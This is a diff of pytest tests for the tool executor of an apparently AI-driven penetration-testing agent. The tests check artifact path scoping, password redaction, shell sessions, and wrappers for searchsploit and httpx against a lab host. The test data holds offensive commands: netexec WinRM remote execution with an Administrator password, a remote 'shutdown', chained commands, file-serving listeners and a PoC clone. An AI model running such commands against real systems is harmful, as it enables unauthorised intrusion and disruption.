+    module_path = tool_root / "modules" / "exploit.rb"
+    module_path.parent.mkdir(parents=True)
+    module_path.write_text("class Exploit\nend\n", encoding="utf-8")
+    monkeypatch.setenv("NETSEC_LOCAL_READ_ROOTS", str(tool_root))
+
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path / "runs")
+    executor = ToolExecutor(store, dry_run=False)
+    tool = registry.get("local_file_read")
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(tool.id, {"path": str(module_path), "max_chars": 80}),
+        ),
+    )
+
+    assert output.status == "success"
+    assert "class Exploit" in output.stdout
+
+
+def test_local_file_write_artifact_normalizes_existing_run_artifact_path(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path / "runs")
+    executor = ToolExecutor(store, dry_run=False)
+    write_tool = registry.get("local_file_write_artifact")
+    model_seen_path = Path("artifacts") / "runs" / store.run_id / "artifacts" / "proofs" / "l4.py"
+
+    output = executor.execute(
+        write_tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(write_tool.id, {"path": str(model_seen_path), "content": "print('proof')"}),
+        ),
+    )
+
+    expected = store.run_dir / "artifacts" / "proofs" / "l4.py"
+    assert output.status == "success"
+    assert expected.exists()
+    assert not (store.run_dir / "artifacts" / model_seen_path).exists()
+
+
+def test_local_file_write_artifact_maps_artifacts_prefix_to_current_run(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path / "runs")
+    executor = ToolExecutor(store, dry_run=False)
+    write_tool = registry.get("local_file_write_artifact")
+    global_artifact = Path.cwd() / "artifacts" / "unit-parent-artifact-should-not-exist.py"
+    if global_artifact.exists():
+        global_artifact.unlink()
+
+    output = executor.execute(
+        write_tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                write_tool.id,
+                {"path": "artifacts/unit-parent-artifact-should-not-exist.py", "content": "print('scoped')"},
+            ),
+        ),
+    )
+
+    expected = store.run_dir / "artifacts" / "unit-parent-artifact-should-not-exist.py"
+    assert output.status == "success"
+    assert expected.exists()
+    assert not global_artifact.exists()
+    assert '"artifact_relative_path": "unit-parent-artifact-should-not-exist.py"' in output.stdout
+
+
+def test_local_file_write_artifact_maps_absolute_project_artifact_to_current_run(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path / "runs")
+    executor = ToolExecutor(store, dry_run=False)
+    write_tool = registry.get("local_file_write_artifact")
+    global_artifact = Path.cwd() / "artifacts" / "unit-absolute-parent-artifact-should-not-exist.py"
+    if global_artifact.exists():
+        global_artifact.unlink()
+
+    output = executor.execute(
+        write_tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(write_tool.id, {"path": str(global_artifact), "content": "print('scoped')"}),
+        ),
+    )
+
+    expected = store.run_dir / "artifacts" / "unit-absolute-parent-artifact-should-not-exist.py"
+    assert output.status == "success"
+    assert expected.exists()
+    assert not global_artifact.exists()
+    assert '"artifact_relative_path": "unit-absolute-parent-artifact-should-not-exist.py"' in output.stdout
+
+
+def test_local_file_write_artifact_strips_nested_run_prefix_under_artifact_root(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path / "runs")
+    executor = ToolExecutor(store, dry_run=False)
+    write_tool = registry.get("local_file_write_artifact")
+    nested = store.run_dir / "artifacts" / "runs" / store.run_id / "SUMMARY.txt"
+
+    output = executor.execute(
+        write_tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(write_tool.id, {"path": str(nested), "content": "summary"}),
+        ),
+    )
+
+    expected = store.run_dir / "artifacts" / "SUMMARY.txt"
+    assert output.status == "success"
+    assert expected.exists()
+    assert '"artifact_relative_path": "SUMMARY.txt"' in output.stdout
+    assert not nested.exists()
+
+
+def test_local_file_write_artifact_reports_run_root_url_path(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path / "runs")
+    executor = ToolExecutor(store, dry_run=False)
+    write_tool = registry.get("local_file_write_artifact")
+
+    output = executor.execute(
+        write_tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(write_tool.id, {"path": "exploit.xml", "content": "<beans/>"}),
+        ),
+    )
+
+    assert output.status == "success"
+    assert '"run_relative_path": "artifacts/exploit.xml"' in output.stdout
+    assert '"if_serving_run_root_url_path": "/artifacts/exploit.xml"' in output.stdout
+    assert '"if_serving_artifacts_dir_url_path": "/exploit.xml"' in output.stdout
+
+
+def test_local_shell_command_allows_kali_shell_and_redacts(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    tool = registry.get("local_shell_command")
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                tool.id,
+                {
+                    "command": "python3 -m pip install pywinrm && netexec winrm 192.168.78.130 -u Administrator -p secret -x whoami",
+                },
+            ),
+        ),
+    )
+
+    assert output.status == "dry_run"
+    assert output.command[:2] == ("sh", "-lc")
+    assert "python3 -m pip install pywinrm" in output.command[2]
+    assert "secret" not in output.command[2]
+    assert "<redacted>" in output.command[2]
+    assert "secret" not in output.request_arguments["command"]
+
+
+def test_executor_uses_noninteractive_stdin_defaults_for_local_commands(tmp_path: Path, monkeypatch) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=False, registry=registry)
+    tool = registry.get("local_shell_command")
+    call = ToolCall(tool_id=tool.id, arguments={"command": "printf probe"})
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+
+    recorded: dict[str, Any] = {}
+
+    def fake_run(*args: Any, **kwargs: Any) -> Any:
+        recorded["stdin"] = kwargs.get("stdin")
+        recorded["input"] = kwargs.get("input")
+        recorded["start_new_session"] = kwargs.get("start_new_session")
+
+        class Result:
+            returncode = 0
+            stdout = "probe\n"
+            stderr = ""
+
+        return Result()
+
+    monkeypatch.setattr("agent.core.executor.subprocess.run", fake_run)
+
+    output = executor.execute(tool, decision)
+
+    assert output.status == "success"
+    assert recorded["stdin"] is subprocess.DEVNULL
+    assert recorded["input"] is None
+    assert recorded["start_new_session"] is True
+
+
+def test_executor_uses_input_without_stdin_when_local_command_has_stdin(tmp_path: Path, monkeypatch) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=False, registry=registry)
+    tool = registry.get("local_shell_command")
+    call = ToolCall(tool_id=tool.id, arguments={"command": "cat", "stdin": "probe\n"})
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+
+    recorded: dict[str, Any] = {}
+
+    def fake_run(*args: Any, **kwargs: Any) -> Any:
+        recorded["stdin_present"] = "stdin" in kwargs
+        recorded["stdin"] = kwargs.get("stdin")
+        recorded["input"] = kwargs.get("input")
+
+        class Result:
+            returncode = 0
+            stdout = "probe\n"
+            stderr = ""
+
+        return Result()
+
+    monkeypatch.setattr("agent.core.executor.subprocess.run", fake_run)
+
+    output = executor.execute(tool, decision)
+
+    assert output.status == "success"
+    assert recorded["stdin_present"] is False
+    assert recorded["stdin"] is None
+    assert recorded["input"] == "probe\n"
+    assert "<stdin>" in output.command
+
+
+def test_executor_uses_input_without_stdin_for_external_tool_stdin(tmp_path: Path, monkeypatch) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=False, registry=registry)
+    tool = registry.get("httpx_probe")
+    call = ToolCall(tool_id=tool.id, arguments={"urls_or_hosts": ["http://192.168.78.130:8161"], "probes": "-title"})
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+
+    recorded: dict[str, Any] = {}
+
+    monkeypatch.setattr("agent.core.executor.shutil.which", lambda _binary: "/usr/bin/pd-httpx")
+
+    def fake_run(*args: Any, **kwargs: Any) -> Any:
+        recorded["args"] = args
+        recorded["stdin_present"] = "stdin" in kwargs
+        recorded["stdin"] = kwargs.get("stdin")
+        recorded["input"] = kwargs.get("input")
+
+        class Result:
+            returncode = 0
+            stdout = '{"url":"http://192.168.78.130:8161","status_code":200}\n'
+            stderr = ""
+
+        return Result()
+
+    monkeypatch.setattr("agent.core.executor.subprocess.run", fake_run)
+
+    output = executor.execute(tool, decision)
+
+    assert output.status == "success"
+    assert recorded["stdin_present"] is False
+    assert recorded["stdin"] is None
+    assert "http://192.168.78.130:8161" in recorded["input"]
+
+
+def test_target_shell_command_uses_requested_bounded_timeout(tmp_path: Path, monkeypatch) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=False, registry=registry)
+    tool = registry.get("target_shell_command")
+    call = ToolCall(
+        tool_id=tool.id,
+        arguments={"target": "192.168.78.130", "command": "echo PWNED && sleep 10", "timeout_seconds": 7},
+    )
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+
+    recorded: dict[str, Any] = {}
+
+    def fake_run(*args: Any, **kwargs: Any) -> Any:
+        recorded["args"] = args
+        recorded["timeout"] = kwargs.get("timeout")
+        recorded["stdin"] = kwargs.get("stdin")
+        recorded["input"] = kwargs.get("input")
+
+        class Result:
+            returncode = 0
+            stdout = "PWNED\n"
+            stderr = ""
+
+        return Result()
+
+    monkeypatch.setattr("agent.core.executor.subprocess.run", fake_run)
+
+    output = executor.execute(tool, decision)
+
+    assert output.status == "success"
+    assert recorded["timeout"] == 7
+    assert recorded["stdin"] is subprocess.DEVNULL
+    assert recorded["input"] is None
+
+
+def test_executor_uses_input_without_stdin_for_external_stdin_tools(tmp_path: Path, monkeypatch) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=False, registry=registry)
+    tool = registry.get("httpx_probe")
+    call = ToolCall(tool_id=tool.id, arguments={"urls_or_hosts": ["http://192.168.78.130:8161"], "probes": "-title"})
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+
+    recorded: dict[str, Any] = {}
+
+    def fake_run(*args: Any, **kwargs: Any) -> Any:
+        recorded["stdin_present"] = "stdin" in kwargs
+        recorded["stdin"] = kwargs.get("stdin")
+        recorded["input"] = kwargs.get("input")
+
+        class Result:
+            returncode = 0
+            stdout = '{"url":"http://192.168.78.130:8161","title":"probe"}\n'
+            stderr = ""
+
+        return Result()
+
+    monkeypatch.setattr("agent.core.executor.shutil.which", lambda _binary: "/usr/bin/pd-httpx")
+    monkeypatch.setattr("agent.core.executor.subprocess.run", fake_run)
+
+    output = executor.execute(tool, decision)
+
+    assert output.status == "success"
+    assert recorded["stdin_present"] is False
+    assert recorded["stdin"] is None
+    assert recorded["input"] == "http://192.168.78.130:8161\n"
+    assert "<stdin>" in output.command
+
+
+def test_executor_external_subprocess_value_error_returns_tool_output(tmp_path: Path, monkeypatch) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=False, registry=registry)
+    tool = registry.get("httpx_probe")
+    call = ToolCall(tool_id=tool.id, arguments={"urls_or_hosts": ["http://192.168.78.130:8161"], "probes": "-title"})
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+
+    monkeypatch.setattr("agent.core.executor.shutil.which", lambda _binary: "/usr/bin/pd-httpx")
+
+    def fake_run(*_args: Any, **_kwargs: Any) -> Any:
+        raise ValueError("stdin and input arguments may not both be used.")
+
+    monkeypatch.setattr("agent.core.executor.subprocess.run", fake_run)
+
+    output = executor.execute(tool, decision)
+
+    assert output.status == "failed"
+    assert output.returncode == 1
+    assert "ValueError" in output.stderr
+    assert "stdin and input arguments" in output.stderr
+
+
+def test_executor_local_internal_runtime_error_returns_tool_output(tmp_path: Path, monkeypatch) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=False, registry=registry)
+    tool = registry.get("kali_bash_exec")
+    call = ToolCall(tool_id=tool.id, arguments={"command": "echo probe", "session_id": "broken"})
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+
+    class BrokenManager:
+        def exec(self, **_: Any) -> Any:
+            raise RuntimeError("Kali bash session stdin is closed.")
+
+    monkeypatch.setattr("agent.core.executor.bash_manager", lambda: BrokenManager())
+
+    output = executor.execute(tool, decision)
+
+    assert output.status == "failed"
+    assert output.returncode == 1
+    assert "RuntimeError" in output.stderr
+    assert "stdin is closed" in output.stderr
+
+
+def test_kali_bash_tools_build_persistent_operator_shell_commands(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    exec_tool = registry.get("kali_bash_exec")
+    status_tool = registry.get("kali_bash_status")
+    kill_tool = registry.get("kali_bash_kill")
+
+    output = executor.execute(
+        exec_tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                exec_tool.id,
+                {
+                    "session_id": "l4-proof",
+                    "cwd": ".",
+                    "command": "python3 -m pip install pywinrm && python3 poc.py --password secret",
+                    "background": True,
+                },
+            ),
+        ),
+    )
+    status = executor.execute(
+        status_tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(status_tool.id, {"session_id": "l4-proof", "job_id": "job-1"})),
+    )
+    killed = executor.execute(
+        kill_tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(kill_tool.id, {"job_id": "job-1"})),
+    )
+
+    assert output.status == "dry_run"
+    assert output.command[:3] == ("kali-bash", "exec", "--session")
+    assert "l4-proof" in output.command
+    assert "--background" in output.command
+    assert "<redacted>" in output.command[-1]
+    assert "secret" not in output.request_arguments["command"]
+    assert status.command == ("kali-bash", "status", "--session", "l4-proof", "--job", "job-1")
+    assert killed.command == ("kali-bash", "kill", "--job", "job-1")
+
+
+def test_kali_bash_exec_normalizes_trailing_ampersand_listener_to_managed_background(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    tool = registry.get("kali_bash_exec")
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(tool.id, {"command": "python3 -m http.server 8080 &"}),
+        ),
+    )
+
+    assert output.status == "dry_run"
+    assert "--background" in output.command
+    assert output.request_arguments["background"] is True
+    assert output.request_arguments["command"] == "python3 -m http.server 8080"
+
+
+def test_kali_bash_exec_materializes_complex_multiline_python_dash_c(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    tool = registry.get("kali_bash_exec")
+    inline = """python3 -c '
+import socket
+fmt = struct.unpack('>q', b'12345678')[0]
+print(f"proof {fmt}")
+'"""
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(tool.id, {"command": inline})),
+    )
+
+    generated = list((store.run_dir / "artifacts" / "generated-scripts").glob("inline-python-*.py"))
+    assert output.status == "dry_run"
+    assert generated
+    assert "python3" in output.command[-1]
+    assert str(generated[0]) in output.command[-1]
+    assert "struct.unpack('>q'" in generated[0].read_text(encoding="utf-8")
+    assert "materialized multiline interpreter command" in output.request_arguments["evidence_goal"]
+
+
+def test_target_shell_command_materializes_multiline_python_dash_c(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    tool = registry.get("target_shell_command")
+    inline = "python3 -c '\nprint(\"remote proof\")\n'"
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(tool.id, {"target": "192.168.78.130", "command": inline})),
+    )
+
+    generated = list((store.run_dir / "artifacts" / "generated-scripts").glob("inline-python-*.py"))
+    assert output.status == "dry_run"
+    assert generated
+    assert str(generated[0]) in output.command[-1]
+
+
+def test_kali_bash_exec_extends_short_timeout_for_dependency_setup(tmp_path: Path, monkeypatch) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=False)
+    tool = registry.get("kali_bash_exec")
+    recorded: dict[str, Any] = {}
+
+    class FakeResult:
+        status = "success"
+        returncode = 0
+        stdout = "done"
+        stderr = ""
+        session = {"session_id": "default", "alive": True}
+        job = {}
+        terminated = False
+
+        def to_dict(self) -> dict[str, Any]:
+            return {
+                "status": self.status,
+                "returncode": self.returncode,
+                "stdout": self.stdout,
+                "stderr": self.stderr,
+                "session": self.session,
+                "job": self.job,
+            }
+
+    class FakeManager:
+        def exec(self, **kwargs: Any) -> FakeResult:
+            recorded.update(kwargs)
+            return FakeResult()
+
+    monkeypatch.setattr("agent.core.executor.bash_manager", lambda: FakeManager())
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(tool.id, {"command": "git clone https://example.invalid/poc.git /tmp/poc", "timeout_seconds": 15}),
+        ),
+    )
+
+    assert output.status == "success"
+    assert recorded["timeout_seconds"] == 120
+    assert output.request_arguments["timeout_seconds"] == 120
+
+
+def test_kali_bash_session_starts_detached_from_controlling_tty(tmp_path: Path, monkeypatch) -> None:
+    from agent.integrations import kali_shell
+
+    captured: dict[str, Any] = {}
+
+    class FakeProcess:
+        pid = 4321
+
+        def __init__(self) -> None:
+            self.stdin = None
+            self.stdout = None
+            self.stderr = None
+
+        def poll(self) -> int | None:
+            return None
+
+    def fake_popen(*args: Any, **kwargs: Any) -> Any:
+        captured["args"] = args
+        captured["kwargs"] = kwargs
+        return FakeProcess()
+
+    monkeypatch.setattr(kali_shell.subprocess, "Popen", fake_popen)
+    monkeypatch.setattr(kali_shell.time, "sleep", lambda *_args, **_kwargs: None)
+    monkeypatch.setattr(kali_shell, "_select_shell", lambda: ["/bin/bash", "--noprofile", "--norc"])
+    monkeypatch.setattr(kali_shell._BashSession, "_drain_queues", lambda self: None)
+    monkeypatch.setattr(
+        kali_shell._BashSession,
+        "_write",
+        lambda self, text: captured.setdefault("shell_command", text),
+    )
+    monkeypatch.setattr(
+        kali_shell._BashSession,
+        "_collect_until_marker",
+        lambda self, marker, timeout_seconds: ("", "", f"{marker}:DONE:0:{Path.cwd().resolve()}", False),
+    )
+
+    manager = kali_shell.KaliBashManager()
+    session = manager._sessions.get("detached")
+    assert session is None
+    manager.exec(
+        session_id="detached",
+        command="echo probe",
+        cwd=None,
+        env=None,
+        stdin=None,
+        timeout_seconds=1,
+        background=False,
+        log_dir=tmp_path,
+    )
+
+    kwargs = captured["kwargs"]
+    assert kwargs["start_new_session"] is True
+    assert kwargs["stdin"] == subprocess.PIPE
+    assert kwargs["stdout"] == subprocess.PIPE
+    assert kwargs["stderr"] == subprocess.PIPE
+    assert kwargs["cwd"] == str(Path.cwd().resolve())
+    assert kwargs["env"]["GIT_TERMINAL_PROMPT"] == "0"
+    assert kwargs["env"]["PIP_NO_INPUT"] == "1"
+    assert kwargs["env"]["DEBIAN_FRONTEND"] == "noninteractive"
+    assert kwargs["env"]["PYTHONUNBUFFERED"] == "1"
+    assert "--noprofile" in captured["args"][0]
+    assert "-i" not in captured["args"][0]
+
+
+def test_kali_bash_status_includes_log_excerpt(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    session_store = SessionStore(store.run_dir, store.run_id)
+    session_store.write_kali_shell_state(
+        {
+            "kind": "exec",
+            "session_id": "l4-proof",
+            "job_id": "job-1",
+            "session": {"session_id": "l4-proof", "cwd": str(tmp_path)},
+            "job": {"job_id": "job-1", "pid": 1234, "log_path": str(tmp_path / "shell-jobs" / "job-1.log")},
+            "summary": "kali_bash_exec success",
+        }
+    )
+    (tmp_path / "shell-jobs").mkdir(parents=True, exist_ok=True)
+    (tmp_path / "shell-jobs" / "job-1.log").write_text("Listening...\nGET /proof from 192.168.78.130\n", encoding="utf-8")
+    executor = ToolExecutor(store, dry_run=False, session_store=session_store)
+    status_tool = registry.get("kali_bash_status")
+
+    output = executor.execute(
+        status_tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(status_tool.id, {"session_id": "l4-proof"})),
+    )
+
+    assert output.status == "success"
+    assert "GET /proof" in output.stdout
+    findings = output.parsed_findings
+    assert any(item.get("type") == "kali_bash_result" for item in findings)
+    assert any(item.get("type") == "target_command_result" for item in findings)
+
+
+def test_kali_bash_background_jobs_are_launched_detached(tmp_path: Path, monkeypatch) -> None:
+    from agent.integrations import kali_shell
+
+    captured: dict[str, Any] = {}
+
+    class FakeProcess:
+        pid = 4321
+
+        def __init__(self) -> None:
+            self.stdin = None
+            self.stdout = None
+            self.stderr = None
+
+        def poll(self) -> int | None:
+            return None
+
+    def fake_popen(*args: Any, **kwargs: Any) -> Any:
+        captured["args"] = args
+        captured["kwargs"] = kwargs
+        return FakeProcess()
+
+    def fake_which(binary: str) -> str | None:
+        mapping = {
+            "bash": "/bin/bash",
+            "setsid": "/usr/bin/setsid",
+        }
+        return mapping.get(binary)
+
+    monkeypatch.setattr(kali_shell.subprocess, "Popen", fake_popen)
+    monkeypatch.setattr(kali_shell.shutil, "which", fake_which)
+    monkeypatch.setattr(kali_shell.time, "sleep", lambda *_args, **_kwargs: None)
+    monkeypatch.setattr(kali_shell, "_select_shell", lambda: ["/bin/bash", "--noprofile", "--norc"])
+    monkeypatch.setattr(kali_shell._BashSession, "_drain_queues", lambda self: None)
+
+    def fake_write(self: Any, text: str) -> None:
+        captured["shell_command"] = text
+
+    monkeypatch.setattr(kali_shell._BashSession, "_write", fake_write)
+    monkeypatch.setattr(
+        kali_shell._BashSession,
+        "_collect_until_marker",
+        lambda self, marker, timeout_seconds: ("", "", f"{marker}:BG:9999:{Path.cwd().resolve()}:{tmp_path / 'job.log'}", False),
+    )
+
+    manager = kali_shell.KaliBashManager()
+    result = manager.exec(
+        session_id="listener",
+        command="python3 -m http.server 8000",
+        cwd=None,
+        env=None,
+        stdin=None,
+        timeout_seconds=1,
+        background=True,
+        log_dir=tmp_path,
+    )
+
+    assert result.status == "success"
+    assert "/usr/bin/setsid" in captured["shell_command"]
+    assert "< /dev/null" in captured["shell_command"]
+    assert "2>&1" in captured["shell_command"]
+
+
+def test_target_shell_command_builds_scoped_verification_command(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    tool = registry.get("target_shell_command")
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                tool.id,
+                {
+                    "target": "192.168.78.130",
+                    "command": "netexec winrm 192.168.78.130 -u admin -p candidate:http_admin_admin -x whoami",
+                },
+            ),
+        ),
+    )
+    chained = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(tool.id, {"target": "192.168.78.130", "command": "netexec winrm 192.168.78.130 -x whoami; id"}),
+        ),
+    )
+    destructive = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(tool.id, {"target": "192.168.78.130", "command": "netexec winrm 192.168.78.130 -x shutdown"}),
+        ),
+    )
+
+    assert output.status == "dry_run"
+    assert output.command[:2] == ("sh", "-lc")
+    assert "netexec winrm 192.168.78.130" in output.command[2]
+    assert "<redacted>" in output.command[2]
+    assert "<redacted>" in output.request_arguments["command"]
+    assert "candidate:http_admin_admin" not in output.request_arguments["command"]
+    assert chained.status == "dry_run"
+    assert destructive.status == "dry_run"
+
+
+def test_target_shell_command_normalizes_cmd_alias(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    tool = registry.get("target_shell_command")
+
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(tool.id, {"target": "192.168.78.130", "cmd": "curl -s http://192.168.78.130/proof.txt"}),
+        ),
+    )
+
+    assert output.status == "dry_run"
+    assert output.command == ("sh", "-lc", "curl -s http://192.168.78.130/proof.txt")
+    assert output.request_arguments["command"] == "curl -s http://192.168.78.130/proof.txt"
+
+
+def test_target_shell_command_allows_python_and_shell_style_command(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+    tool = registry.get("target_shell_command")
+
+    output = executor.execute(
+        tool,
+            PolicyDecision(
+                Decision.ALLOW,
+                ("test",),
+                ToolCall(
+                    tool.id,
+                    {
+                        "target": "192.168.78.130",
+                        "command": "python3 -c 'print(\"probe 192.168.78.130\")' | head -n 1",
+                    },
+                ),
+            ),
+    )
+
+    assert output.status == "dry_run"
+    assert output.command[:2] == ("sh", "-lc")
+    assert "python3" in output.command[2]
+
+
+def test_searchsploit_lookup_uses_kali_compatible_arguments(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+
+    tool = registry.get("searchsploit_lookup")
+    call = ToolCall(tool_id=tool.id, arguments={"query": "Apache ActiveMQ 5.18.2"})
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+    output = executor.execute(tool, decision)
+
+    assert output.status == "dry_run"
+    assert output.command == ("searchsploit", "-s", "Apache ActiveMQ 5.18.2")
+    assert "--colour" not in output.command
+
+
+def test_httpx_probe_uses_stdin_target_feed(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+
+    tool = registry.get("httpx_probe")
+    call = ToolCall(tool_id=tool.id, arguments={"urls_or_hosts": ["http://192.168.78.130:8161"], "probes": "-title"})
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+    output = executor.execute(tool, decision)
+
+    assert output.status == "dry_run"
+    assert output.command[:4] == ("pd-httpx", "-silent", "-json", "-no-color")
+    assert "<stdin>" in output.command
+
+
+def test_executor_builds_python_probe_runner_from_repo_relative_path(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path)
+    executor = ToolExecutor(store, dry_run=True)
+
+    script = tmp_path / "probe.py"
+    script.write_text("print('hello')\n", encoding="utf-8")
+
+    tool = registry.get("python_probe_runner")
+    call = ToolCall(tool_id=tool.id, arguments={"script_ref": str(script), "argv": ["--example"]})
+    decision = PolicyDecision(Decision.ALLOW, ("test",), call)
+    output = executor.execute(tool, decision)
+
+    assert output.status == "dry_run"
+    assert output.command[:2] == ("python3", str(script))
+
+
+def test_python_probe_runner_resolves_current_run_artifact_script(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path / "runs")
+    executor = ToolExecutor(store, dry_run=True)
+    script = store.run_dir / "artifacts" / "winrm_exec.py"
+    script.parent.mkdir(parents=True, exist_ok=True)
+    script.write_text("print('ok')\n", encoding="utf-8")
+
+    tool = registry.get("python_probe_runner")
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(tool.id, {"script_ref": f"artifacts/runs/{store.run_id}/winrm_exec.py"}),
+        ),
+    )
+
+    assert output.status == "dry_run"
+    assert output.command[:2] == ("python3", str(script))
+
+
+def test_python_probe_runner_prefers_current_run_artifact_over_project_artifacts_cwd(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path / "runs")
+    executor = ToolExecutor(store, dry_run=True)
+    run_script = store.run_dir / "artifacts" / "same_name_probe.py"
+    run_script.parent.mkdir(parents=True, exist_ok=True)
+    run_script.write_text("print('run')\n", encoding="utf-8")
+    project_artifacts = Path.cwd() / "artifacts"
+    project_artifacts.mkdir(exist_ok=True)
+    global_script = project_artifacts / "same_name_probe.py"
+    original_global = global_script.read_text(encoding="utf-8", errors="replace") if global_script.exists() else None
+    global_script.write_text("print('global')\n", encoding="utf-8")
+    try:
+        tool = registry.get("python_probe_runner")
+        output = executor.execute(
+            tool,
+            PolicyDecision(
+                Decision.ALLOW,
+                ("test",),
+                ToolCall(tool.id, {"script_ref": "same_name_probe.py", "cwd": str(project_artifacts)}),
+            ),
+        )
+    finally:
+        if original_global is None:
+            global_script.unlink(missing_ok=True)
+        else:
+            global_script.write_text(original_global, encoding="utf-8")
+
+    assert output.status == "dry_run"
+    assert output.command[:2] == ("python3", str(run_script))
+
+
+def test_python_probe_runner_marks_stderr_traceback_as_failed(tmp_path: Path, monkeypatch: Any) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path / "runs")
+    executor = ToolExecutor(store, dry_run=False)
